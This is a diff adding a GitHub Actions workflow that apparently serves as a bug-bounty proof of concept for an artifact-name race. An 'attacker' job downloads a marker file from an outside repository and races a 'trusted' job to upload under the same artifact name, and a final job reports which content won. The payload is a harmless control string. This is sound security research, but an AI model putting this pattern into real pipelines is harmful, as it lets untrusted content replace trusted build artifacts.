@@ -1,0 +1,41 @@
+name: Owned artifact name race 20261211
+on:
+  push:
+    paths:
+      - '.github/workflows/h1-artifact-name-race-20261211.yml'
+permissions:
+  contents: read
+jobs:
+  trusted:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          printf 'TRUSTED_CONTROL_20261211\n' > payload.txt
+          sleep 10
+      - uses: actions/upload-artifact@v7
+        with:
+          name: h1-name-race-${{ github.run_id }}
+          path: payload.txt
+          overwrite: false
+  attacker:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          curl --fail --silent --show-error --location --max-time 15 'https://raw.githubusercontent.com/broodkiller-1/h1-reusable-host-20261124/main/h1-upload-control-broodkiller-1-20261127.txt' --output payload.txt
+          sleep 10
+      - uses: actions/upload-artifact@v7
+        with:
+          name: h1-name-race-${{ github.run_id }}
+          path: payload.txt
+          overwrite: false
+  observe:
+    needs: [trusted, attacker]
+    if: always()
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/download-artifact@v8
+        with:
+          name: h1-name-race-${{ github.run_id }}
+          path: observed
+      - run: |
+          if test -f observed/payload.txt; then sha256sum observed/payload.txt; cat observed/payload.txt; else echo 'NO_ARTIFACT'; fi
